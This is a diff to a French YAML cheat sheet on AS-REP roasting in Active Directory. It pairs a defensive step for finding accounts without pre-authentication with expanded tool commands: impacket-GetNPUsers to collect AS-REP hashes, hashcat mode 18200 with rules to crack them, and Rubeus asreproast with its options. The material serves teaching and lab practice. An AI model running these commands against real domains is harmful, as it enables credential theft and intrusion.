@@ -80,5 +80,5 @@ sections:
       - "**Parade** : trouver et corriger les comptes concernés (`Get-ADUser -Filter {DoesNotRequirePreAuth -eq $True}`), ou les doter d'un mot de passe long et surveillé."
   - titre: Outils
     points:
-      - "`impacket-GetNPUsers domaine/ -usersfile comptes.txt -format hashcat -outputfile hashes.txt`"
-      - "`hashcat -m 18200 hashes.txt wordlist.txt` ; côté Windows, `Rubeus asreproast /format:hashcat`."
+      - "`impacket-GetNPUsers domaine.lab/ -usersfile comptes.txt -dc-ip 10.0.0.10 -format hashcat -outputfile asrep.txt` — sans `-usersfile`, un compte quelconque suffit pour énumérer les cibles : `impacket-GetNPUsers domaine.lab/utilisateur:motdepasse -dc-ip 10.0.0.10 -request -outputfile asrep.txt`."
+      - "`hashcat -m 18200 asrep.txt wordlist.txt -r rules/best64.rule` ; côté Windows (session du domaine) : `Rubeus.exe asreproast /domain:domaine.lab /dc:dc01.domaine.lab /format:hashcat /outfile:asrep.txt` — `/ou:` pour une UO, `/ldaps` pour du LDAP signé."
